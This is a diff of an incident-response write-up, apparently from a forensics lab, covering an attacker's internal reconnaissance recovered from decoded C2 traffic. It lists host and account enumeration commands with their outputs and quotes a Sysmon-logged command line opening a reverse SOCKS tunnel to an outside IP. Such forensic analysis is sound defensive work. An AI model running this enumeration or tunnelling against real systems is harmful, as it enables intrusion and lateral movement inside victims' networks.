@@ -1,192 +1,44 @@
-# Internal Reconnaissance – C2 Traffic Analysis
+# Stage 4 - Internal reconnaissance
 
-## 1. Investigation Overview
+The commands in this stage were recovered by decoding the `q` parameter of the C2 requests. Each screenshot is a CyberChef From Base64 step over one captured value, so the commands below are what the operator actually sent, not a reconstruction.
 
-Following the identification of external network indicators, further investigation revealed that the malicious binary continuously communicated with the attacker's Command and Control (C2) infrastructure.
+## The commands, in the order they were decoded
 
-Analysis of the captured network traffic revealed encoded data containing commands executed by the attacker and their corresponding outputs.
+| # | Decoded command | What came back |
+| --- | --- | --- |
+| 1 | `whoami` | `tempest\benimaru` |
+| 2 | `pwd` | `C:\Windows\system32` |
+| 3 | `dir C:\Users` | `benimaru`, `Public`, `rimuru` |
+| 4 | `net users` | `Administrator`, `benimaru`, `DefaultAccount`, `Guest`, `rimuru`, `WDAGUtilityAccount` |
+| 5 | `net localgroup administrators` | `Administrator`, `rimuru` |
+| 6 | `dir C:\users\benimaru\Desktop` | `automation.ps1` (268 bytes), `Microsoft Edge.lnk` (1446 bytes) |
+| 7 | `dir C:\Users\benimaru\documents` | no listing captured in this screenshot |
+| 8 | `cat C:\Users\Benimaru\Desktop\automation.ps1` | the script body, including a credential |
 
-This discovery indicates that the compromised workstation was being used for remote command execution and information gathering.
+Evidence: [command.1.png.png](../../Evidence/05-Internal-Reconnaissance/command.1.png.png), [command.2.png.png](../../Evidence/05-Internal-Reconnaissance/command.2.png.png), [encodded.command.3.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.3.png), [encodded.command.4.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.4.png), [encodded.command.5.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.5.png), [encodded.command.6.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.6.png), [encodded.command.7.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.7.png), [encodded.command.8.png](../../Evidence/05-Internal-Reconnaissance/encodded.command.8.png)
 
-## 2. Key Findings
+## What the operator was after
 
-The investigation identified the following:
+The first two commands are orientation: who am I, where am I. `dir C:\Users` and `net users` answer a different question, which is who else is on this machine. The answer includes a second real account, `rimuru`, and the next command asks which accounts are administrators. `rimuru` is one of them; `benimaru`, the account the intrusion started from, is not.
 
-- The malicious binary maintained repeated communication with the identified C2 infrastructure.
-- Encoded strings were present within the captured network traffic.
-- Decoding the captured data revealed attacker-issued commands and their execution outputs.
-- The network traffic provided evidence of internal reconnaissance activity.
+So the reconnaissance was not looking for files. It was looking for a route from the user account it had to an account with more authority on the same host, and it found one.
 
-## 3. Understanding Command and Control Communication
+The desktop listing then picked out a single interesting file by name and size, and the last command reads it. The script builds a PowerShell `PSCredential` from a username and a hard-coded password stored in plaintext in the file, which is exactly what an operator looking to move to another account would want to read. The password itself is not reproduced in this write-up.
 
-Command and Control (C2) refers to communication between a compromised system and infrastructure controlled by an attacker.
+## The tunnel opens at the same time
 
-In this incident, the C2 communication provided a channel through which the attacker could send commands to the compromised workstation and receive execution results.
+Sysmon Event ID 1 at `2022-06-20 17:18:48.723`, filtered on `ch.exe`, gives:
 
-The observed communication can be represented as follows:
-
-```text
-Attacker
-   |
-   v
-C2 Infrastructure
-   |
-   | Commands
-   v
-Compromised Workstation
-   |
-   | Command Execution
-   v
-Command Output
-   |
-   v
-C2 Infrastructure
+```
+"C:\Users\benimaru\Downloads\ch.exe" client 167.71.199.191:8080 R:socks
 ```
 
-## 4. Network Traffic Investigation with Brim
+The process has no company, description or original filename recorded, so it is unsigned or stripped. The arguments ask for a reverse SOCKS proxy back to the delivery host, which turns the infected host into an entry point for anything the operator wants to reach inside the network without sending a new tool to the machine.
 
-Brim was used to investigate HTTP traffic associated with the identified malicious C2 domain.
+Evidence: [reverse.socks .7.png](../../Evidence/05-Internal-Reconnaissance/reverse.socks%20.7.png)
 
-### Investigation Filter
+## What this does not show
 
-```text
-_path=="http" "<replace domain>" id.resp_p==<replace port> | cut ts, host, id.resp_p, uri | sort ts
-```
-
-### Filter Breakdown
-
-| Expression | Purpose |
-|---|---|
-| `_path=="http"` | Select HTTP network events. |
-| `"<replace domain>"` | Filter events containing the identified domain. |
-| `id.resp_p==<replace port>` | Restrict results to the specified destination response port. |
-| `cut ts, host, id.resp_p, uri` | Display relevant HTTP fields. |
-| `sort ts` | Sort events chronologically. |
-
-### Investigation Objectives
-
-The resulting HTTP events can help identify:
-
-- Communication timestamps.
-- C2 hostnames.
-- Destination ports.
-- Requested URIs.
-- Repeated communication patterns.
-
-## 5. Encoded Command Analysis
-
-The captured network traffic contained encoded strings that could be decoded to reveal the commands sent by the attacker and the corresponding command outputs.
-
-The analysis focuses on:
-
-1. Locating network events containing encoded data.
-2. Extracting the encoded strings.
-3. Identifying the encoding format.
-4. Decoding the captured content.
-5. Examining the recovered commands.
-6. Analyzing the returned execution output.
-
-The decoded commands are important forensic evidence because they reveal the attacker's activities on the compromised workstation.
-
-## 6. Internal Reconnaissance Investigation
-
-Since the attacker had already established access to the workstation, the investigation focused on identifying endpoint enumeration activity.
-
-Relevant areas of investigation include:
-
-- System information discovery.
-- Current user identification.
-- User and group enumeration.
-- Network configuration discovery.
-- Internal network enumeration.
-- Running process discovery.
-
-These activities help determine what information the attacker attempted to collect after gaining access.
-
-## 7. Endpoint and Network Correlation
-
-The investigation uses two primary data sources:
-
-**Packet Capture:**
-- Identifies C2 communication.
-- Reveals encoded commands and returned output.
-- Establishes communication timestamps and network indicators.
-
-**Sysmon Logs:**
-- Identifies process execution.
-- Correlates suspicious processes with network activity.
-- Helps reconstruct the attacker's execution sequence.
-
-Combining these sources provides a more complete understanding of the reconnaissance activity.
-
-## 8. Investigation Significance
-
-The continuous C2 communication and recovered command data provide evidence that the attacker was actively interacting with the compromised workstation.
-
-This stage is particularly important because it helps distinguish initial payload execution from subsequent attacker-controlled activities.
-
-## 9. Investigation Status
-
-**Confirmed Findings:**
-- Repeated communication with malicious C2 infrastructure.
-- Encoded command data present in network traffic.
-- Network traffic contains attacker commands and execution output.
-- Internal reconnaissance activity identified.
-
-**Pending Detailed Documentation:**
-- Exact decoded commands.
-- Corresponding command outputs.
-- Specific enumeration techniques.
-- Related process identifiers.
-- Communication timestamps.
-
-**Status:** Internal Reconnaissance Identified – Command-Level Analysis Required.
-## 7. Evidence and Visual Analysis
-
-The following screenshots document command execution and encoded data observed during the internal reconnaissance stage.
-
-### 7.1 Command Execution – First Observation
-
-![Command 1](../../Evidence/05-Internal-Reconnaissance/command.1.png.png)
-
-### 7.2 Command Execution – Second Observation
-
-![Command 2](../../Evidence/05-Internal-Reconnaissance/command.2.png.png)
-
-### 7.3 Encoded Command – Evidence 1
-
-![Encoded Command 1](../../Evidence/05-Internal-Reconnaissance/encodded.command.3.png)
-
-### 7.4 Encoded Command – Evidence 2
-
-![Encoded Command 2](../../Evidence/05-Internal-Reconnaissance/encodded.command.4.png)
-
-### 7.5 Encoded Command – Evidence 3
-
-![Encoded Command 3](../../Evidence/05-Internal-Reconnaissance/encodded.command.5.png)
-
-### 7.6 Encoded Command – Evidence 4
-
-![Encoded Command 4](../../Evidence/05-Internal-Reconnaissance/encodded.command.6.png)
-
-### 7.7 Encoded Command – Evidence 5
-
-![Encoded Command 5](../../Evidence/05-Internal-Reconnaissance/encodded.command.7.png)
-
-### 7.8 Encoded Command – Evidence 6
-
-![Encoded Command 6](../../Evidence/05-Internal-Reconnaissance/encodded.command.8.png)
-
-## 8. Evidence Correlation
-
-The command execution screenshots and encoded data provide evidence for investigating the attacker's internal reconnaissance activity.
-
-The analysis should correlate:
-
-- Commands observed in network traffic.
-- Encoded command data.
-- Decoded command content.
-- Command execution timestamps.
-- Related Sysmon process events.
-
-The exact commands and their outputs should be documented based on the verified forensic evidence.
+- The command list is only as complete as the captured values. Commands whose output was never decoded into a screenshot are not in this repository.
+- No successful use of the credential found in `automation.ps1`. Reading it and using it are different events, and only the first is in evidence here.
+- Command 7 returned nothing usable in the screenshot, so whether `Documents` held anything is not recorded.
